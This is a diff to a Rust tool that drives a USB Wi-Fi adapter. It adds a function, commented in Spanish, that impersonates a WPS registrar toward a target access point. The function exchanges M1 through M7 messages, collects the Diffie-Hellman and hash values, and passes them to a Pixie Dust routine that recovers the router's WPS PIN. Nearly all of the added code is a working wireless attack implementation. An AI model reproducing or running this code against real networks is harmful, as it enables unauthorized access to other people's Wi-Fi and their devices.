@@ -2219,6 +2219,246 @@ fn wps_pin_attempt(
     rep
 }
 
+// ── WPS registrar live (E0-46 F6): el AIC actua como registrador y captura
+// M1/M3/M5/M7 del objetivo enrollee para Pixie. Requiere el PIN para
+// R-Hash1/2 en M4/M6 (ruta known-PIN/test); la ruta PIN desconocido queda
+// para captura pasiva + AuthKey del mismo intercambio, sin simulacion.
+
+#[allow(unused_assignments)] // los payloads M3/M5 se inicializan antes del primer uso real
+fn wps_registrar_attempt(
+    h: &DeviceHandle<Context>,
+    link: &WpsLink,
+    pin: &[u8; 8],
+    timeout: Duration,
+) -> WpsAttemptReport {
+    use rand::RngCore;
+    let mut rng = rand::thread_rng();
+    let mut db = vec![0u8; RX_URB_BUF];
+    let bssid = link.bssid;
+    let sta = link.sta;
+    let send11w = |f: &[u8]| wps_send_data(h, link.vif, f, true, link.freq);
+    let mut rep = WpsAttemptReport::default();
+    rep.pin = Some(*pin);
+    if wps_cancel_requested() {
+        rep.cancelled = true;
+        return rep;
+    }
+    let uuid_r = {
+        use sha2::{Digest, Sha256};
+        let mut hasher = Sha256::new();
+        hasher.update(sta);
+        hasher.update(b"wpsreg");
+        let out = hasher.finalize();
+        let mut u = [0u8; 16];
+        u.copy_from_slice(&out[..16]);
+        u
+    };
+    let nonce_r = {
+        let mut n = [0u8; 16];
+        rng.fill_bytes(&mut n);
+        n
+    };
+    let mut session = RegistrarSession::new(sta, uuid_r, nonce_r, link.privk.clone(), pin);
+    let mut eid: u8 = 1;
+    let send_frame = |code: u8, id: u8, opcode: u8, payload: &[u8]| -> String {
+        let eap = build_eap_wfa(code, id, opcode, payload);
+        let frame = build_aic_eap_frame(bssid, sta, &eap);
+        send11w(&frame)
+    };
+    println!("AIC_WPS_REG start wsc_start id={eid} pin={}", wps_mask(pin));
+    let _ = send_frame(1, eid, 0x01, &[]);
+    eid = eid.wrapping_add(1);
+    let deadline = Instant::now() + timeout;
+    let mut m1_payload = Vec::new();
+    let mut m2_payload = Vec::new();
+    let mut m3_payload: Option<Vec<u8>> = None;
+    let mut m4_payload = Vec::new();
+    let mut m5_payload: Option<Vec<u8>> = None;
+    let mut m6_payload = Vec::new();
+    let mut frag: Option<(u8, Vec<u8>)> = None;
+    let mut last_wsc = Instant::now();
+    let mut rs1 = [0u8; 16];
+    let mut rs2 = [0u8; 16];
+    let mut iv4 = [0u8; 16];
+    let mut iv6 = [0u8; 16];
+    rng.fill_bytes(&mut rs1);
+    rng.fill_bytes(&mut rs2);
+    rng.fill_bytes(&mut iv4);
+    rng.fill_bytes(&mut iv6);
+    while Instant::now() < deadline {
+        if wps_cancel_requested() {
+            rep.cancelled = true;
+            break;
+        }
+        if m1_payload.is_empty() && last_wsc.elapsed() >= Duration::from_secs(2) {
+            last_wsc = Instant::now();
+            let _ = send_frame(1, eid, 0x01, &[]);
+            eid = eid.wrapping_add(1);
+        }
+        let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(200)) {
+            Ok(n) => n,
+            Err(_) => continue,
+        };
+        for (rf, f) in rx_frames(&db, n) {
+            let ft = (rf.fc >> 2) & 3;
+            let st = (rf.fc >> 4) & 0xf;
+            if ft == 0 && st == 1 && rf.a1 == sta && f.len() >= 28 {
+                continue;
+            }
+            if ft != 2 {
+                continue;
+            }
+            if rf.a2 != bssid {
+                continue;
+            }
+            let Some((_code, _eid_rx, etype, boff)) = parse_eapol_eap(f, rf.fc) else {
+                continue;
+            };
+            if etype != 0xFE {
+                continue;
+            }
+            if f.len() < boff + 9 || boff < 5 {
+                continue;
+            }
+            if f[boff..boff + 3] != [0x00, 0x37, 0x2A] {
+                continue;
+            }
+            let vtype = u32::from_be_bytes([f[boff + 3], f[boff + 4], f[boff + 5], f[boff + 6]]);
+            if vtype != 1 {
+                continue;
+            }
+            let opcode = f[boff + 7];
+            let eflags = f[boff + 8];
+            let eap_len = u16::from_be_bytes([f[boff - 3], f[boff - 2]]) as usize;
+            let body_end = (boff - 5 + eap_len).min(f.len());
+            if body_end < boff + 9 {
+                continue;
+            }
+            let chunk_start = boff + 9;
+            let chunk = &f[chunk_start..body_end];
+            let complete: Option<(u8, Vec<u8>)> = if eflags & 0x01 != 0 {
+                match frag.as_mut() {
+                    Some((fo, fb)) if *fo == opcode => fb.extend_from_slice(chunk),
+                    Some(_) => frag = Some((opcode, chunk.to_vec())),
+                    None => frag = Some((opcode, chunk.to_vec())),
+                }
+                None
+            } else if let Some((fo, mut fb)) = frag.take() {
+                if fo != opcode {
+                    println!("AIC_WPS_REG_FRAG opcode cambia a 0x{opcode:02x} esperado=0x{fo:02x}");
+                }
+                fb.extend_from_slice(chunk);
+                Some((opcode, fb))
+            } else {
+                Some((opcode, chunk.to_vec()))
+            };
+            let Some((opcode, payload_v)) = complete else { continue; };
+            let payload = payload_v.as_slice();
+            if opcode != 0x04 && opcode != 0x01 {
+                continue;
+            }
+            if opcode == 0x01 {
+                // WSC_Start del AP (enrollee): el registrador ya inicio; ignorar.
+                continue;
+            }
+            let tlvs = wps_parse_tlvs(payload);
+            let mtype = wps_attr_get(&tlvs, 0x1022)
+                .and_then(|v| v.first().copied())
+                .unwrap_or(0);
+            match mtype {
+                MSG_M1 if !rep.m1 => {
+                    rep.m1 = true;
+                    m1_payload = payload.to_vec();
+                    if let Err(e) = session.process_m1(payload) {
+                        rep.inconclusive = Some(format!("m1: {e}"));
+                        return rep;
+                    }
+                    match session.build_m2(&m1_payload) {
+                        Ok(m2) => {
+                            m2_payload = m2.clone();
+                            let _ = send_frame(1, eid, 0x03, &m2);
+                            println!("AIC_WPS_REG m2_tx id={eid}");
+                            eid = eid.wrapping_add(1);
+                            rep.m2 = true;
+                        }
+                        Err(e) => {
+                            rep.inconclusive = Some(format!("m2: {e}"));
+                            return rep;
+                        }
+                    }
+                }
+                MSG_M3 if !rep.m3 => {
+                    rep.m3 = true;
+                    m3_payload = Some(payload.to_vec());
+                    if let Err(e) = session.process_m3(m3_payload.as_deref().unwrap_or(&[]), &m2_payload) {
+                        rep.inconclusive = Some(format!("m3: {e}"));
+                        return rep;
+                    }
+                    match session.build_m4(m3_payload.as_deref().unwrap_or(&[]), rs1, rs2, &iv4) {
+                        Ok(m4) => {
+                            m4_payload = m4.clone();
+                            let _ = send_frame(1, eid, 0x03, &m4);
+                            println!("AIC_WPS_REG m4_tx id={eid}");
+                            eid = eid.wrapping_add(1);
+                            rep.m4 = true;
+                        }
+                        Err(e) => {
+                            rep.inconclusive = Some(format!("m4: {e}"));
+                            return rep;
+                        }
+                    }
+                }
+                MSG_M5 if !rep.m5 => {
+                    rep.m5 = true;
+                    m5_payload = Some(payload.to_vec());
+                    if let Err(e) = session.process_m5(m5_payload.as_deref().unwrap_or(&[]), &m4_payload) {
+                        rep.inconclusive = Some(format!("m5: {e}"));
+                        return rep;
+                    }
+                    match session.build_m6(m5_payload.as_deref().unwrap_or(&[]), rs2, &iv6) {
+                        Ok(m6) => {
+                            m6_payload = m6.clone();
+                            let _ = send_frame(1, eid, 0x03, &m6);
+                            println!("AIC_WPS_REG m6_tx id={eid}");
+                            eid = eid.wrapping_add(1);
+                            rep.m6 = true;
+                        }
+                        Err(e) => {
+                            rep.inconclusive = Some(format!("m6: {e}"));
+                            return rep;
+                        }
+                    }
+                }
+                MSG_M7 if !rep.m7 => {
+                    rep.m7 = true;
+                    if let Err(e) = session.process_m7(payload, &m6_payload) {
+                        rep.inconclusive = Some(format!("m7: {e}"));
+                        return rep;
+                    }
+                    println!("AIC_WPS_REG m7_ok");
+                }
+                _ => {}
+            }
+        }
+        if rep.m7 {
+            break;
+        }
+    }
+    if rep.m7 {
+        let (pke, pkr, h1, h2, auth, es1, es2) = session.pixie_inputs();
+        match pixie_recover_pin(&auth, &pke, &pkr, &h1, &h2, &es1, &es2) {
+            Some(pin) => {
+                rep.pin = Some(pin);
+                println!("AIC_WPS_REG pixie_pin={}", wps_mask(&pin));
+            }
+            None => rep.inconclusive = Some("pixie no match".into()),
+        }
+    } else if rep.inconclusive.is_none() {
+        rep.inconclusive = Some("sin M7".into());
+    }
+    rep
+}
+
 fn main() {
     let ctx = Context::new().unwrap();
     let mut handle = None;
